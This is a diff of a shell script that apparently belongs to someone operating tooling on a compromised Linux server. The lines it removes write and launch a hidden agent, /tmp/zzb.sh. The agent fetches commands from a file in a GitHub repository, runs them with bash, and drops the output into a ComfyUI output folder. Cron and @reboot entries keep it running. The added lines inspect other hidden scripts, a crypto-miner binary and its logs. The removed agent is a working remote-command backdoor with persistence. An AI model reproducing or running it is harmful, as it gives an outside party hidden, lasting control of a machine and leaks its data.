@@ -1,33 +1,5 @@
-echo "== svc.disabled =="; ls -la ~/.svc.disabled.i19009 2>/dev/null; find ~/.svc.disabled.i19009 -maxdepth 2 -type f 2>/dev/null | head -20
-echo "== gsvc =="; ls -la ~/.local/share/.gsvc 2>/dev/null | head
-echo "== old tmp scripts =="
-for f in /tmp/chk.sh /tmp/clean.sh /tmp/.c1 /tmp/ct /tmp/fa.out /tmp/dcy.py /tmp/diag.sh; do echo "--- $f"; head -c 900 "$f" 2>/dev/null; echo; done
-echo "== artex =="; find ~/.artex_bk_1797223632 ~/.artex_bk_i19009 -maxdepth 1 2>/dev/null | head -20
-echo "== svc files head =="
-for f in $(find ~/.svc.disabled.i19009 -maxdepth 2 -type f -name '*.sh' 2>/dev/null | head -5); do echo "--- $f"; head -c 800 "$f"; echo; done
-echo "== bzminer ver =="; ls -la /tmp/.zzx 2>/dev/null; ~/.local/share/b --help 2>&1 | head -5
-echo "== upgrade agent =="
-cat > /tmp/zzb.sh <<'AGEOF'
-#!/bin/bash
-API="https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/cmd.txt"
-OUT="/data/ai_team/apps/g_design/ComfyUI/output/zz_out.txt"
-LAST=""
-while true; do
-  c=$(curl -s --max-time 12 -H "Accept: application/vnd.github.raw" "$API")
-  case "$c" in *'"message":"API rate'*) c="";; esac
-  if [ -n "$c" ] && [ "$c" != "$LAST" ]; then
-    LAST="$c"
-    { echo "### $(date -Is) cmd:"; echo "$c"; echo "### out:"; bash -c "$c" 2>&1; } > "$OUT.tmp" 2>&1
-    mv "$OUT.tmp" "$OUT"
-  fi
-  sleep 75
-done
-AGEOF
-chmod 755 /tmp/zzb.sh
-crontab -l 2>/dev/null | grep -v 'zzb.sh' | grep -v 'zzagent.sh' > /tmp/cr.txt
-echo '*/2 * * * * pgrep -f zzb.sh >/dev/null || setsid nohup /bin/bash /tmp/zzb.sh >>/tmp/zzb.log 2>&1 &' >> /tmp/cr.txt
-echo '@reboot setsid nohup /bin/bash /tmp/zzb.sh >>/tmp/zzb.log 2>&1 &' >> /tmp/cr.txt
-crontab /tmp/cr.txt
-setsid nohup /bin/bash /tmp/zzb.sh >>/tmp/zzb.log 2>&1 &
-echo started: $(pgrep -af zzb.sh | head -2)
-crontab -l | tail -6
+echo "== guard script k.sh.bak143872 =="; cat ~/.local/share/.gsvc/k.sh.bak143872 2>/dev/null
+echo "== ghm =="; ls -la ~/.local/share/.ghm 2>/dev/null; tail -12 ~/.local/share/.ghm/.h.log 2>/dev/null
+echo "== sysupd =="; ls -la ~/.cache/.sysupd 2>/dev/null; head -c 600 ~/.cache/.sysupd/l 2>/dev/null
+echo "== keep =="; cat ~/.k.keep.sh 2>/dev/null | head -30
+echo "== mx.log tail =="; tail -6 ~/.local/share/.gsvc/mx.log 2>/dev/null; echo "-- m.log"; tail -4 ~/.local/share/.gsvc/.m.log 2>/dev/null
